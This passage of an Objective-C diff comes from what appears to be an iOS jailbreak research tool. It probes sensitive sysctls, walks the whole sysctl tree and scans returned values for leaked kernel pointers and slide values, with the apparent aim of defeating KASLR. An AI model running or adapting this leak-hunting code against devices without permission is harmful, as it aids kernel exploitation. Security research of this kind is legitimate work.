+                a88_id[@"kern.boottime"] = [NSString stringWithFormat:@"FAIL rc=%d errno=%d", a88_bt_rc, a88_bt_e];
+                a88_emit([NSString stringWithFormat:@"JB88-A: kern.boottime = FAIL rc=%d errno=%d (%s) oldlen=%lu", a88_bt_rc, a88_bt_e, strerror(a88_bt_e), (unsigned long)a88_btlen]);
+            }
+            usleep(2000);
+        }
+
+        // ---- A.4 Known-denied set, recorded as data. VERIFIED in kern_newsysctl.c:
+        //      sysctl_root() resolves the OID first; a NODE with no handler at the end of
+        //      the name returns ENOENT (:1789-1796), an absent name returns ENOENT from
+        //      name2oid (:1743-1746), and mac_system_check_sysctlbyname() runs only AFTER
+        //      the OID was found (:1907-1918), where the sandbox answers EPERM. So errno
+        //      separates absent(2) from exists-but-denied(1). sysctlnametomib() is the
+        //      independent existence oracle: it can succeed on a name whose VALUE we are
+        //      not allowed to read, and a88_mib_ok records whether that oracle was itself
+        //      reachable, so a blanket denial of sysctl.name2oid is visible instead of
+        //      every mib= column silently reading n/a. Its *sizep is in ELEMENTS --
+        //      confirmed by the SDK declaration int *__counted_by(*sizep) (sysctl.h:1451)
+        //      and by Libc/main/gen/FreeBSD/sysctlnametomib.c (*sizep *= sizeof(int) ...).
+        //      Note kern.slide is CTLTYPE_INT returning vm_kernel_slide ? 1 : 0
+        //      (kern_sysctl.c:4225-4237), i.e. a boolean, never the slide value.
+        if (!isr_stopped()) {
+            const char *a88_prb[] = { "kern.slide", "kern.bootargs", "kern.uuid",
+                "security.mac.sandbox", "kern.kernel_slide", "kern.bootsessionuuid",
+                "kern.osproductversioncompat" };
+            int a88_nprb = (int)(sizeof(a88_prb) / sizeof(a88_prb[0]));
+            for (int a88_i = 0; a88_i < a88_nprb && !isr_stopped(); a88_i++) {
+                NSString *a88_k = [NSString stringWithUTF8String:a88_prb[a88_i]];
+                int a88_mib[CTL_MAXNAME];
+                size_t a88_mibn = CTL_MAXNAME;           // ELEMENTS, not bytes (Libc contract)
+                memset(a88_mib, 0, sizeof(a88_mib));
+                errno = 0;
+                int a88_m_rc = sysctlnametomib(a88_prb[a88_i], a88_mib, &a88_mibn);
+                int a88_m_e = errno;
+                if (a88_m_rc == 0) { a88_mib_ok++; }
+                NSMutableString *a88_mibs = [NSMutableString string];
+                if (a88_m_rc == 0) {
+                    for (size_t a88_j = 0; a88_j < a88_mibn && a88_j < (size_t)CTL_MAXNAME; a88_j++) {
+                        if (a88_j > 0) { [a88_mibs appendString:@"."]; }
+                        [a88_mibs appendFormat:@"%d", a88_mib[a88_j]];
+                    }
+                } else {
+                    [a88_mibs appendFormat:@"n/a(errno=%d)", a88_m_e];
+                }
+                char a88_pbuf[1024];                     // BOOT_LINE_LENGTH == 1024 on arm64
+                size_t a88_plen = sizeof(a88_pbuf);      // RE-INIT before EVERY call
+                memset(a88_pbuf, 0, sizeof(a88_pbuf));
+                errno = 0;
+                int a88_rc = sysctlbyname(a88_prb[a88_i], a88_pbuf, &a88_plen, NULL, 0);
+                int a88_e = errno;
+                if (a88_rc == 0) {
+                    // Hardening: a88_plen is a kernel-returned length about to index
+                    // a88_pbuf. userland_sysctl() does clamp *retval to req.oldlen, so this
+                    // should be unreachable -- clamp anyway, it costs one branch.
+                    if (a88_plen > sizeof(a88_pbuf)) { a88_plen = sizeof(a88_pbuf); }
+                    // FIX: >= 1, not > 1. sysctl_io_string always emits strlen+1, so an
+                    // EMPTY readable string (e.g. kern.bootargs on a production device)
+                    // arrives as exactly 1 byte and must decode as str:"" , not raw bytes.
+                    int a88_printable = (a88_plen >= 1 && a88_pbuf[a88_plen - 1] == '\0');
+                    for (size_t a88_j = 0; a88_printable && a88_j + 1 < a88_plen; a88_j++) {
+                        unsigned char a88_ch = (unsigned char)a88_pbuf[a88_j];
+                        if (a88_ch < 0x20 || a88_ch > 0x7e) { a88_printable = 0; }
+                    }
+                    NSString *a88_v = nil;
+                    if (a88_printable) {
+                        NSString *a88_s = [NSString stringWithUTF8String:a88_pbuf];
+                        a88_v = a88_s ? [NSString stringWithFormat:@"str:\"%@\"", a88_s] : @"str:<non-utf8>";
+                    } else if (a88_plen == 4) {
+                        int32_t a88_iv = 0;
+                        memcpy(&a88_iv, a88_pbuf, 4);
+                        a88_v = [NSString stringWithFormat:@"int:%d", a88_iv];
+                    } else if (a88_plen == 8) {
+                        uint64_t a88_qv = 0;
+                        memcpy(&a88_qv, a88_pbuf, 8);
+                        a88_v = [NSString stringWithFormat:@"quad:0x%llx", a88_qv];
+                    } else {
+                        a88_v = [NSString stringWithFormat:@"raw:%lu bytes", (unsigned long)a88_plen];
+                    }
+                    a88_id[a88_k] = a88_v;
+                    a88_ok++;
+                    a88_emit([NSString stringWithFormat:@"JB88-A: %@ mib=%@ READABLE %@ (%lu bytes)", a88_k, a88_mibs, a88_v, (unsigned long)a88_plen]);
+                } else {
+                    // FIX: a name that sysctlnametomib RESOLVED is PROVEN to exist. Never
+                    // count it as absent -- "in the tree but the leaf refused" and "not in
+                    // the tree" are different facts and must not share a counter.
+                    NSString *a88_cls = @"OTHER";
+                    if (a88_e == EPERM) { a88_cls = @"EXISTS_DENIED"; a88_denied++; }
+                    else if (a88_e == ENOENT && a88_m_rc == 0) { a88_cls = @"EXISTS_NODE_NO_LEAF"; a88_node++; }
+                    else if (a88_e == ENOENT) { a88_cls = @"ABSENT"; a88_absent++; }
+                    else if (a88_m_rc == 0) { a88_cls = @"EXISTS_OTHER"; a88_node++; }
+                    else { a88_other++; }
+                    a88_id[a88_k] = [NSString stringWithFormat:@"%@ errno=%d mib=%@", a88_cls, a88_e, a88_mibs];
+                    a88_emit([NSString stringWithFormat:@"JB88-A: %@ mib=%@ %@ rc=%d errno=%d (%s)", a88_k, a88_mibs, a88_cls, a88_rc, a88_e, strerror(a88_e)]);
+                }
+            }
+            usleep(2000);
+        }
+
+        // ---- A.5 Extract the xnu token and stamp results[]. Runs unconditionally: a
+        //      stopped run still gets whatever was collected.
+        //      The Darwin banner ends "...; root:xnu-13432.2.10~2/RELEASE_ARM64_T8110" at
+        //      END OF LINE, so there is no trailing space to split on. Keep the full tail,
+        //      and ALSO split it on '/' so the bare version and the RELEASE_ARM64_T<soc>
+        //      platform token land in their own keys -- the latter is the field that
+        //      independently confirms the SoC.
+        NSString *a88_xnu = @"unknown";
+        NSString *a88_xnu_ver = @"unknown";
+        NSString *a88_plat = @"unknown";
+        NSString *a88_kver = a88_id[@"kern.version"];
+        if ([a88_kver isKindOfClass:[NSString class]]) {
+            NSRange a88_r = [a88_kver rangeOfString:@"xnu-"];
+            if (a88_r.location != NSNotFound) {
+                NSString *a88_tail = [a88_kver substringFromIndex:a88_r.location];
+                NSRange a88_sp = [a88_tail rangeOfString:@" "];
+                if (a88_sp.location != NSNotFound) { a88_tail = [a88_tail substringToIndex:a88_sp.location]; }
+                a88_xnu = a88_tail;
+                NSRange a88_sl = [a88_tail rangeOfString:@"/"];
+                if (a88_sl.location != NSNotFound) {
+                    a88_xnu_ver = [a88_tail substringToIndex:a88_sl.location];
+                    a88_plat = [a88_tail substringFromIndex:a88_sl.location + 1];
+                } else {
+                    a88_xnu_ver = a88_tail;
+                }
+            }
+        }
+        a88_id[@"xnu_token"] = a88_xnu;
+        a88_id[@"xnu_version"] = a88_xnu_ver;
+        a88_id[@"kernel_platform"] = a88_plat;
+        results[@"A_identity"] = a88_id;
+        results[@"A_xnu"] = a88_xnu;
+        results[@"A_xnu_version"] = a88_xnu_ver;
+        results[@"A_platform"] = a88_plat;
+        results[@"A_ok"] = @(a88_ok);
+        results[@"A_denied"] = @(a88_denied);
+        results[@"A_absent"] = @(a88_absent);
+        results[@"A_exists_no_leaf"] = @(a88_node);
+        results[@"A_other"] = @(a88_other);
+        results[@"A_mib_resolved"] = @(a88_mib_ok);
+        results[@"A_stopped"] = isr_stopped() ? @YES : @NO;
+        a88_emit([NSString stringWithFormat:@"JB88-A: XNU token = %@", a88_xnu]);
+        a88_emit([NSString stringWithFormat:@"JB88-A: XNU version = %@  platform = %@", a88_xnu_ver, a88_plat]);
+        // Summary lines bypass the detail cap: they must always be emitted.
+        if (a88_suppressed > 0) {
+            NSString *a88_sup = [NSString stringWithFormat:@"JB88-A: detail cap %d reached, %d further lines suppressed", a88_line_cap, a88_suppressed];
+            log(a88_sup);
+            isr_append_log(@"JB88-census.log", a88_sup);
+        }
+        results[@"A_lines_suppressed"] = @(a88_suppressed);
+        NSString *a88_done = [NSString stringWithFormat:@"JB88-A: Done. ok=%d denied=%d exists_no_leaf=%d absent=%d other=%d mib_resolved=%d", a88_ok, a88_denied, a88_node, a88_absent, a88_other, a88_mib_ok];
+        log(a88_done);
+        isr_append_log(@"JB88-census.log", a88_done);
+        // =================== END VECTOR A ===================
+// =====================================================================================
+// VECTOR B — full sysctl MIB walk: every OID, every readable leaf, kptr scan.
+// Pasted into the shared body of iosurface_kaslr_census(), after VECTOR A.
+// Every identifier declared here is b88_-prefixed; `log`, `done`, `results`,
+// isr_stopped(), isr_checkpoint() and isr_append_log() come from the enclosing scope.
+// Exports for the final verdict line: b88_walked, b88_readable, b88_denied, b88_kptrHits.
+//
+// NOTE: no #include here. This block lands INSIDE a function body, where a header
+// include is ill-formed. <sys/sysctl.h>, <errno.h>, <unistd.h> and string.h's
+// memcpy/memset/memcmp/strerror are already available in IOSurfaceResearch.m.
+// The #ifndef guards below are preprocessor-only and are no-ops on the current SDK;
+// they exist so a future SDK reshuffle degrades to the verified XNU values rather
+// than failing to build, and they are idempotent if a sibling vector pastes the same.
+// =====================================================================================
+#ifndef CTL_KERN
+#define CTL_KERN        1
+#endif
+#ifndef CTLTYPE
+#define CTLTYPE         0xf
+#endif
+#ifndef CTLTYPE_NODE
+#define CTLTYPE_NODE    1
+#endif
+#ifndef CTLTYPE_INT
+#define CTLTYPE_INT     2
+#endif
+#ifndef CTLTYPE_STRING
+#define CTLTYPE_STRING  3
+#endif
+#ifndef CTLTYPE_QUAD
+#define CTLTYPE_QUAD    4
+#endif
+#ifndef CTLTYPE_OPAQUE
+#define CTLTYPE_OPAQUE  5
+#endif
+#ifndef CTLFLAG_RD
+#define CTLFLAG_RD      0x80000000
+#endif
+
+        // -----------------------------------------------------------------------------
+        // Constants, verified against apple-oss-distributions/xnu @ main:
+        //   bsd/sys/sysctl.h          -> CTL_MAXNAME 12 (NOT the FreeBSD 24),
+        //                                CTLTYPE_* 1..5, CTLFLAG_RD 0x80000000
+        //   bsd/kern/kern_newsysctl.c -> SYSCTL_PROC(_sysctl, 0, debug)
+        //                                SYSCTL_NODE(_sysctl, 1, name)
+        //                                SYSCTL_NODE(_sysctl, 2, next)
+        //                                SYSCTL_PROC(_sysctl, 3, name2oid)
+        //                                SYSCTL_NODE(_sysctl, 4, oidfmt)
+        //                                SYSCTL_NODE(_sysctl, 5, oiddescr)
+        //                                There is no OID 6 on XNU.
+        // Arrays are sized 24 ints (2x headroom) but the kernel is only ever told it
+        // may write 12 ints, and any returned length > 12 aborts the walk.
+        // -----------------------------------------------------------------------------
+        enum {
+            b88_CTL_SYSCTL          = 0,    // magic meta node (CTL_UNSPEC)
+            b88_CTL_SYSCTL_NAME     = 1,    // OID  -> dotted name string
+            b88_CTL_SYSCTL_NEXT     = 2,    // OID  -> next OID in tree order
+            b88_CTL_SYSCTL_NAME2OID = 3,    // name -> OID            (unused here)
+            b88_CTL_SYSCTL_OIDFMT   = 4,    // OID  -> u_int kind + char fmt[]
+            b88_CTL_SYSCTL_OIDDESCR = 5,    // OID  -> description string
+            b88_CTL_MAXNAME         = 12,   // XNU value
+            // kern_newsysctl.c rejects namelen > CTL_MAXNAME (and namelen < 2) with
+            // EINVAL, and every meta query spends 2 ints on the {0,N} prefix, so the
+            // deepest OID the meta nodes can address is CTL_MAXNAME - 2.
+            b88_META_MAX_OID        = 10,
+            b88_OID_SLOTS           = 24,
+            b88_VAL_BUF             = 2048,
+            b88_NAME_BUF            = 1024,
+            b88_FMT_BUF             = 256,
+            b88_MAX_ITERS           = 4000,
+            b88_MAX_HIT_RECORDS     = 256,
+            b88_MAX_DENY_RECORDS    = 64,
+            b88_MAX_INVENTORY       = 3000,
+            b88_MAX_DETAIL_LINES    = 40,   // shared detail-line budget (house rule)
+            b88_MAX_NOISE_LINES     = 8,    // per noise class, inside that budget
+            b88_MAX_DESCR_QUERIES   = 32
+        };
+#ifdef CTL_MAXNAME
+        // Loud build failure rather than a silent overflow if the SDK ever disagrees
+        // with the value this walk was written against.
+        _Static_assert(b88_CTL_MAXNAME == CTL_MAXNAME, "VECTOR B: CTL_MAXNAME changed");
+        _Static_assert(b88_META_MAX_OID == CTL_MAXNAME - 2, "VECTOR B: meta prefix budget");
+#endif
+
+        // Everything the tail of this block reads is declared BEFORE the walk loop,
+        // so no break path leaves a variable out of scope (house rule 3).
+        int  b88_curOid[b88_OID_SLOTS];
+        int  b88_nextOid[b88_OID_SLOTS];
+        int  b88_qOid[b88_OID_SLOTS + 2];
+        int  b88_curLen = 0;
+
+        char          b88_nameBuf[b88_NAME_BUF];
+        char          b88_descBuf[b88_FMT_BUF];
+        unsigned char b88_fmtBuf[b88_FMT_BUF];
+        unsigned char b88_valBuf[b88_VAL_BUF];
+
+        // --- exported summary counters (read by the final verdict line) -------------
+        long b88_walked = 0, b88_readable = 0, b88_denied = 0, b88_kptrHits = 0;
+        // --- vector-local counters ---------------------------------------------------
+        long b88_nodeHandlers = 0, b88_emptyReads = 0;
+        long b88_errEPERM = 0, b88_errEACCES = 0, b88_errENOENT = 0, b88_errEINVAL = 0;
+        long b88_errENOMEM = 0, b88_errEISDIR = 0, b88_errOther = 0;
+        long b88_noRdFlag = 0, b88_nameFails = 0, b88_fmtFails = 0, b88_shallowSkipped = 0;
+        long b88_kptrAligned = 0, b88_kptrUnaligned = 0, b88_hitNodes = 0;
+        long b88_allOnes = 0, b88_sextVals = 0, b88_nearHits = 0;
+        long b88_typeInt = 0, b88_typeStr = 0, b88_typeQuad = 0;
+        long b88_typeOpaque = 0, b88_typeOther = 0;
+        long b88_detailLines = 0, b88_descrQueries = 0;
+        long b88_iter = 0;
+        int  b88_walkDone = 0;
+        int  b88_stoppedEarly = 0;
+        int  b88_depthCapped = 0;
+
+        NSMutableArray *b88_hitRecords  = [NSMutableArray array];
+        NSMutableArray *b88_denyRecords = [NSMutableArray array];
+        NSMutableArray *b88_inventory   = [NSMutableArray array];
+        NSMutableArray *b88_slideNodes  = [NSMutableArray array];
+        NSString       *b88_verdict     = @"NO_KPTR";
+
+        log(@"JB88-census-B: === FULL SYSCTL MIB WALK - every OID, every readable leaf ===");
+        log(@"JB88-census-B: meta node 0: NAME=1 NEXT=2 NAME2OID=3 OIDFMT=4 OIDDESCR=5");
+        log([NSString stringWithFormat:@"JB88-census-B: CTL_MAXNAME=%d (XNU value, not BSD 24) meta_max_oid=%d valbuf=%d itercap=%d",
+             (int)b88_CTL_MAXNAME, (int)b88_META_MAX_OID, (int)b88_VAL_BUF, (int)b88_MAX_ITERS]);
+        log(@"JB88-census-B: policy: CTLTYPE_NODE and no-CTLFLAG_RD are RECORDED and READ, not skipped");
+        log([NSString stringWithFormat:@"JB88-census-B: scan stride 4 bytes (aligned+unaligned, tail included); detail lines capped at %d",
+             (int)b88_MAX_DETAIL_LINES]);
+        isr_append_log(@"JB88-census.log", @"JB88-census-B: === FULL SYSCTL MIB WALK start ===");
+
+        // Start at CTL_KERN (1), not at an empty OID. From an empty OID the first node
+        // in tree order is 0.0 == sysctl.debug, a SYSCTL_PROC whose handler dumps the
+        // whole OID tree to the kernel log and then returns ENOENT. Nothing below
+        // CTL_KERN exists except that meta subtree, so starting at 1 loses no real leaf.
+        // sysctl_sysctl_next_ls() with name={1},namelen=1 finds _kern (a handler-less
+        // CTLTYPE_NODE), recurses into it, and returns its first terminal child.
+        memset(b88_curOid, 0, sizeof(b88_curOid));
+        b88_curOid[0] = CTL_KERN;
+        b88_curLen = 1;
+
+        while (!b88_walkDone && b88_iter < (long)b88_MAX_ITERS) {
+          // Drain each iteration's autoreleased strings instead of holding ~4000
+          // iterations' worth alive until the enclosing dispatch block returns.
+          // break/continue out of an @autoreleasepool inside a loop is well-formed.
+          @autoreleasepool {
+            b88_iter++;
+            if (isr_stopped()) { b88_stoppedEarly = 1; break; }   // house rule 7
+
+            // ---- step 0: can the meta nodes still address this OID? ----------------
+            // Without this test a depth cap would surface as "walk end errno=22" and be
+            // indistinguishable from the ENOENT end-of-tree, silently truncating the
+            // walk while still printing a confident NO_KPTR verdict.
+            if (b88_curLen + 2 > (int)b88_CTL_MAXNAME) {
+                log([NSString stringWithFormat:@"JB88-census-B: DEPTH CAP at len=%d - meta queries need curLen<=%d (NOT end of tree)",
+                     b88_curLen, (int)b88_META_MAX_OID]);
+                b88_depthCapped = 1;
+                b88_walkDone = 1;
+                break;
+            }
+
+            // ---- step 1: current OID -> next OID -----------------------------------
+            memset(b88_qOid, 0, sizeof(b88_qOid));
+            b88_qOid[0] = b88_CTL_SYSCTL;
+            b88_qOid[1] = b88_CTL_SYSCTL_NEXT;
+            if (b88_curLen > 0) {
+                memcpy(b88_qOid + 2, b88_curOid, (size_t)b88_curLen * sizeof(int));
+            }
+            memset(b88_nextOid, 0, sizeof(b88_nextOid));
+            // Array is 24 ints; we tell the kernel it may write 12.
+            size_t b88_nextLen = (size_t)b88_CTL_MAXNAME * sizeof(int);
+            errno = 0;
+            int b88_nrc = sysctl(b88_qOid, (u_int)(b88_curLen + 2), b88_nextOid, &b88_nextLen, NULL, 0);
+            if (b88_nrc != 0) {
+                // ENOENT here is the normal end-of-tree signal.
+                log([NSString stringWithFormat:@"JB88-census-B: walk end at iter=%ld errno=%d", b88_iter, errno]);
+                b88_walkDone = 1;
+                break;
+            }
+            int b88_newLen = (int)(b88_nextLen / sizeof(int));
+            if (b88_newLen <= 0 || b88_newLen > (int)b88_CTL_MAXNAME) {
+                log([NSString stringWithFormat:@"JB88-census-B: walk end, implausible next len=%d", b88_newLen]);
+                b88_walkDone = 1;
+                break;
+            }
+            if (b88_newLen == b88_curLen &&
+                memcmp(b88_nextOid, b88_curOid, (size_t)b88_newLen * sizeof(int)) == 0) {
+                log(@"JB88-census-B: walk end, NEXT stopped advancing");
+                b88_walkDone = 1;
+                break;
+            }
+            memcpy(b88_curOid, b88_nextOid, (size_t)b88_newLen * sizeof(int));
+            b88_curLen = b88_newLen;
+            b88_walked++;
+
+            // ---- step 2: OID -> dotted name ----------------------------------------
+            memset(b88_qOid, 0, sizeof(b88_qOid));
+            b88_qOid[0] = b88_CTL_SYSCTL;
+            b88_qOid[1] = b88_CTL_SYSCTL_NAME;
+            memcpy(b88_qOid + 2, b88_curOid, (size_t)b88_curLen * sizeof(int));
+            memset(b88_nameBuf, 0, sizeof(b88_nameBuf));
+            size_t b88_nameLen = sizeof(b88_nameBuf) - 1;
+            errno = 0;
+            int b88_namerc = sysctl(b88_qOid, (u_int)(b88_curLen + 2), b88_nameBuf, &b88_nameLen, NULL, 0);
+            if (b88_namerc != 0 && errno != ENOMEM) {
+                b88_nameFails++;
+                b88_nameBuf[0] = 0;
+            }
+            if (b88_nameLen >= sizeof(b88_nameBuf)) b88_nameLen = sizeof(b88_nameBuf) - 1;
+            b88_nameBuf[b88_nameLen] = 0;
+            NSString *b88_nodeName = [NSString stringWithUTF8String:b88_nameBuf];
+            if (!b88_nodeName || [b88_nodeName length] == 0) {
+                NSMutableString *b88_num = [NSMutableString string];
+                for (int b88_k = 0; b88_k < b88_curLen; b88_k++) {
+                    if (b88_k > 0) [b88_num appendString:@"."];
+                    [b88_num appendFormat:@"%d", b88_curOid[b88_k]];
+                }
+                b88_nodeName = [NSString stringWithFormat:@"<oid %@>", b88_num];
+            }
+
+            // ---- housekeeping, hoisted ABOVE every continue ------------------------
+            // This block used to sit at the BOTTOM of the loop body, below five
+            // `continue` statements, so a milestone landing on an oidfmt failure,
+            // a shallow OID or a denied leaf was lost forever (not deferred: the next
+            // iteration has walked=101, not 100). Progress lines, partial checkpoints
+            // and the watchdog yield all went missing on exactly the runs that needed
+            // them. There is no `continue` between `b88_walked++` and here.
+            if ((b88_walked % 100) == 0) {
+                NSString *b88_prog = [NSString stringWithFormat:
+                                      @"JB88-census-B: progress walked=%ld readable=%ld denied=%ld hits=%ld last=%@",
+                                      b88_walked, b88_readable, b88_denied, b88_kptrHits, b88_nodeName];
+                log(b88_prog);
+                isr_append_log(@"JB88-census.log", b88_prog);
+            }
+            if ((b88_walked % 250) == 0) {
+                results[@"b88_partial_walked"]   = @(b88_walked);
+                results[@"b88_partial_readable"] = @(b88_readable);
+                results[@"b88_partial_hits"]     = @(b88_kptrHits);
+                isr_checkpoint(@"JB88-census-checkpoint.json", results);
+            }
+            if ((b88_walked % 64) == 0) {
+                usleep(200);   // watchdog yield (house rule 8)
+            }
+
+            // ---- step 3: OID -> kind / fmt -----------------------------------------
+            memset(b88_qOid, 0, sizeof(b88_qOid));
+            b88_qOid[0] = b88_CTL_SYSCTL;
+            b88_qOid[1] = b88_CTL_SYSCTL_OIDFMT;
+            memcpy(b88_qOid + 2, b88_curOid, (size_t)b88_curLen * sizeof(int));
+            memset(b88_fmtBuf, 0, sizeof(b88_fmtBuf));
+            size_t b88_fmtLen = sizeof(b88_fmtBuf);
+            errno = 0;
+            int b88_fmtrc = sysctl(b88_qOid, (u_int)(b88_curLen + 2), b88_fmtBuf, &b88_fmtLen, NULL, 0);
+            // sysctl does not clear errno on success, so only trust errno on failure.
+            // The second half of this condition can be true while the call SUCCEEDED.
+            int b88_fmterr = (b88_fmtrc == 0) ? 0 : errno;
+            if (b88_fmtrc != 0 || b88_fmtLen < sizeof(unsigned int)) {
+                // XNU: EISDIR for a malformed request, ENOENT when oid_fmt is NULL.
+                if (b88_fmterr == EISDIR) b88_errEISDIR++;
+                b88_fmtFails++;
+                continue;
+            }
+            // oid_kind is `int` in struct sysctl_oid and oidfmt SYSCTL_OUTs exactly
+            // sizeof(oid_kind) == 4 bytes first, then the NUL-terminated fmt string.
+            unsigned int b88_kind = 0;
+            memcpy(&b88_kind, b88_fmtBuf, sizeof(b88_kind));
+            unsigned int b88_ctype = b88_kind & (unsigned int)CTLTYPE;
+
+            // CTLTYPE_NODE is NOT a reason to skip on XNU. sysctl_sysctl_next_ls()
+            // descends through handler-less nodes and only `return 0`s on a terminal
+            // OID: for a CTLTYPE_NODE it checks `if (oidp->oid_handler) return 0;` and
+            // otherwise RECURSES into the child list. So every CTLTYPE_NODE that
+            // reaches us is handler-backed and readable - kern.proc, kern.procargs,
+            // sysctl.proc_cputype, the *.pcblist handlers, vfs.generic.* - i.e. exactly
+            // the OIDs that marshal live kernel structures into a userspace buffer, and
+            // by a wide margin the likeliest place in the MIB to find an unsanitized
+            // kernel word. Record and then READ.
+            if (b88_ctype == (unsigned int)CTLTYPE_NODE)         b88_nodeHandlers++;
+            else if (b88_ctype == (unsigned int)CTLTYPE_INT)     b88_typeInt++;
+            else if (b88_ctype == (unsigned int)CTLTYPE_STRING)  b88_typeStr++;
+            else if (b88_ctype == (unsigned int)CTLTYPE_QUAD)    b88_typeQuad++;
+            else if (b88_ctype == (unsigned int)CTLTYPE_OPAQUE)  b88_typeOpaque++;
+            else                                                 b88_typeOther++;
+
+            // Likewise CTLFLAG_RD is NOT a read gate on XNU. sysctl_root() never tests
+            // it: CTLFLAG_RD appears zero times in that function. Its only EPERM paths
+            // are the write path (req->newptr && !CTLFLAG_WR), the from_kernel path
+            // (!CTLFLAG_KERN), CTLFLAG_EXPERIMENT, and (req->newptr && req->p). The RD
+            // check is FreeBSD's, not Darwin's. Record the flag, read regardless, and
+            // let the kernel's own errno be the evidence. newp is NULL / newlen 0 at
+            // every call site here, so no write path is ever entered.
+            if ((b88_kind & (unsigned int)CTLFLAG_RD) == 0) b88_noRdFlag++;
+
+            // ---- step 4: read the leaf ---------------------------------------------
+            // kern_newsysctl.c also rejects namelen < 2 with EINVAL. NEXT never returns
+            // a depth-1 OID, but guarding keeps b88_errEINVAL honest if it ever does.
+            if (b88_curLen < 2) { b88_shallowSkipped++; continue; }
+            memset(b88_valBuf, 0, sizeof(b88_valBuf));
+            size_t b88_valLen = sizeof(b88_valBuf);
+            errno = 0;
+            int b88_rrc = sysctl(b88_curOid, (u_int)b88_curLen, b88_valBuf, &b88_valLen, NULL, 0);
+            int b88_rerr = (b88_rrc == 0) ? 0 : errno;
+            if (b88_rrc != 0 && b88_rerr != ENOMEM) {
+                b88_denied++;
+                if (b88_rerr == EPERM)       b88_errEPERM++;
+                else if (b88_rerr == EACCES) b88_errEACCES++;
+                else if (b88_rerr == ENOENT) b88_errENOENT++;
+                else if (b88_rerr == EINVAL) b88_errEINVAL++;
+                else                         b88_errOther++;
+                if ([b88_denyRecords count] < (NSUInteger)b88_MAX_DENY_RECORDS) {
+                    const char *b88_es = strerror(b88_rerr);
+                    NSString *b88_esStr = b88_es ? [NSString stringWithUTF8String:b88_es] : nil;
+                    if (!b88_esStr) b88_esStr = @"?";
+                    [b88_denyRecords addObject:[NSString stringWithFormat:@"%@ errno=%d %@",
+                                                b88_nodeName, b88_rerr, b88_esStr]];
+                }
+                continue;
+            }
+            // On ENOMEM the partial copyout already happened and *oldlenp IS written
+            // back: the syscall epilogue returns early only when (error && error !=
+            // ENOMEM), so ENOMEM falls through to suulong(). valLen can then hold the
+            // FULL required size, hence the unconditional clamp below.
+            if (b88_rerr == ENOMEM) b88_errENOMEM++;
+            if (b88_valLen > sizeof(b88_valBuf)) b88_valLen = sizeof(b88_valBuf);
+            b88_readable++;
+            if (b88_valLen == 0) b88_emptyReads++;
+
+            if ([b88_inventory count] < (NSUInteger)b88_MAX_INVENTORY) {
+                [b88_inventory addObject:[NSString stringWithFormat:@"%@ kind=0x%08x len=%zu%@",
+                                          b88_nodeName, b88_kind, b88_valLen,
+                                          (b88_rerr == ENOMEM ? @" TRUNC" : @"")]];
+            }
+
+            // Anything named like a slide is worth printing whatever it holds.
+            if ([b88_nodeName rangeOfString:@"slide"].location != NSNotFound &&
+                b88_valLen > 0 && b88_valLen <= 8) {
+                uint64_t b88_sv = 0;
+                memcpy(&b88_sv, b88_valBuf, b88_valLen);
+                NSString *b88_slideLine = [NSString stringWithFormat:@"JB88-census-B: [slide?] %@ len=%zu val=0x%llx",
+                                           b88_nodeName, b88_valLen, (unsigned long long)b88_sv];
+                if (b88_detailLines < (long)b88_MAX_DETAIL_LINES) {
+                    b88_detailLines++;
+                    log(b88_slideLine);
+                    isr_append_log(@"JB88-census.log", b88_slideLine);
+                } else if (b88_detailLines == (long)b88_MAX_DETAIL_LINES) {
+                    b88_detailLines++;
+                    log(@"JB88-census-B: detail-line cap reached; remaining findings counted silently");
+                }
+                [b88_slideNodes addObject:[NSString stringWithFormat:@"%@=0x%llx",
+                                           b88_nodeName, (unsigned long long)b88_sv]];
+            }
+
+            // ---- step 5: scan for kernel-space words -------------------------------
+            // Stride 4, not 8. An 8-aligned-only scan cannot see a pointer stored at
+            // offset 4 of a struct (a uint32 field followed by a 64-bit pointer is the
+            // most common leaking layout) and it silently drops the trailing valLen%8
+            // bytes. The advance below adds one final window at valLen-8 whenever
+            // valLen is not a multiple of 4, so no trailing byte is left unscanned.
+            // `off + 8 <= valLen` keeps every read strictly inside b88_valBuf, and the
+            // read goes through memcpy into a uint64_t, so there is no unaligned-access
+            // UB. Worst case 512 windows for a 2048-byte leaf, pure userspace memory.
+            // Unaligned windows overlap two aligned words and can manufacture a false
+            // positive, so they are tagged "@4" and tracked separately as well as being
+            // folded into the headline count.
+            int    b88_nodeHit = 0;
+            size_t b88_off = 0;
+            int    b88_tailScanned = 0;
+            while (b88_off + 8 <= b88_valLen) {
+                uint64_t b88_v = 0;
+                memcpy(&b88_v, b88_valBuf + b88_off, 8);
+                int      b88_aligned = ((b88_off & 7) == 0);
+                uint64_t b88_top24 = b88_v >> 40;
+
+                if (b88_top24 != 0xFFFFFEULL && b88_top24 != 0xFFFFFFULL) {
+                    // Weaker secondary net: any word with 0xFFFF in the top 16.
+                    // Counted on aligned windows only, so overlapping stride-4 windows
+                    // cannot double-count the noise channel.
+                    if (b88_aligned && (b88_v >> 48) == 0xFFFFULL) {
+                        b88_nearHits++;
+                        if (b88_nearHits <= (long)b88_MAX_NOISE_LINES &&
+                            b88_detailLines < (long)b88_MAX_DETAIL_LINES) {
+                            b88_detailLines++;
+                            log([NSString stringWithFormat:@"JB88-census-B: [near] %@ off=%zu val=0x%016llx",
+                                 b88_nodeName, b88_off, (unsigned long long)b88_v]);
+                        }
+                    }
+                } else if (b88_v == 0xFFFFFFFFFFFFFFFFULL) {
+                    // -1 as a 64-bit word trivially matches the predicate.
+                    // Logged bounded, deliberately NOT counted as a hit.
+                    if (b88_aligned) {
+                        b88_allOnes++;
+                        if (b88_allOnes <= (long)b88_MAX_NOISE_LINES &&
+                            b88_detailLines < (long)b88_MAX_DETAIL_LINES) {
+                            b88_detailLines++;
+                            log([NSString stringWithFormat:@"JB88-census-B: [ones] %@ off=%zu val=0xFFFFFFFFFFFFFFFF excluded",
+                                 b88_nodeName, b88_off]);
+                        }
+                    }
+                } else if (b88_v >= 0xFFFFFFFFFFFF0000ULL) {
+                    // Obvious sign-extended small negative (-65536..-1), e.g.
+                    // 0xFFFFFFFFFFFFFF9C == -100. EXCLUDED from the hit count so these
+                    // cannot flood the output or inflate the verdict; logged bounded
+                    // in its own channel so the evidence is still on record.
+                    if (b88_aligned) {
+                        b88_sextVals++;
+                        if (b88_sextVals <= (long)b88_MAX_NOISE_LINES &&
+                            b88_detailLines < (long)b88_MAX_DETAIL_LINES) {
+                            b88_detailLines++;
+                            log([NSString stringWithFormat:@"JB88-census-B: [sext] %@ off=%zu val=0x%016llx excluded",
